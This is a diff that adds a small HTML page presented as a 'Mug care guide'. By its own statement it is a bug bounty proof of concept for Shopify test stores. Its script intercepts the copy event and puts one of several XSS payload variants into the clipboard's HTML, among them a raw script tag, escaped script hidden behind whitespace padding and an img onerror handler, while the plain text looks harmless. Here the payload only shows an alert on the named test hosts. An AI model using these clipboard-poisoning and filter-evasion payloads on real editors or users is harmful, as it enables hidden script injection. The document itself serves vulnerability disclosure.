@@ -1,0 +1,23 @@
+<!doctype html><meta charset="utf-8"><meta name="robots" content="noindex, nofollow"><title>Mug care guide</title>
+<style>body{font:18px sans-serif;margin:40px;max-width:640px}small{color:#777}</style>
+<h1>Mug care guide</h1>
+<p id="t">Wash the mug by hand.</p>
+<p><small>Security demonstration for Shopify's bug bounty, used only on our own test stores. The copied text looks like "Wash the mug by hand.", but the copied HTML holds variant "<span id="v"></span>". At most it shows alert(document.domain) on our own store. <b id="s"></b></small></p>
+<script>
+var enc=function(s){return btoa(encodeURIComponent(s))};
+var esc=function(x){return x.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;')};
+var J="if(/^xenoids-sh4-(a|us)\\./.test(location.hostname))alert(document.domain)";
+var pad=(' '.repeat(90)+'\u200b').repeat(16);
+var T='Wash the mug by hand.';
+var V={
+script:'<p>Wash the mug<script>'+J+'<\/script> by hand.</p>',
+encoded:T+esc('<script>'+J+'<\/script>'),
+encodedpad:T+pad+esc('<script>'+J+'<\/script>')+pad,
+placeholder:'<p>Wash the mug<a data-encoded-tag-name="script" data-encoded-tag-value="'+enc(J)+'"></a> by hand.</p>',
+img:'<p>Wash the mug<img src="https://xenoids.github.io/zq-none.png" width="1" height="1" alt="" onerror="'+J.replace(/"/g,'&quot;')+'"> by hand.</p>',
+control:'<p>'+T+'</p>'
+};
+var k=(location.hash||'#script').slice(1);document.getElementById('v').textContent=k;
+document.addEventListener('copy',function(e){e.clipboardData.setData('text/html',V[k]);e.clipboardData.setData('text/plain',T);e.preventDefault();document.getElementById('s').textContent='Copied '+k});
+addEventListener('hashchange',function(){location.reload()});
+</script>
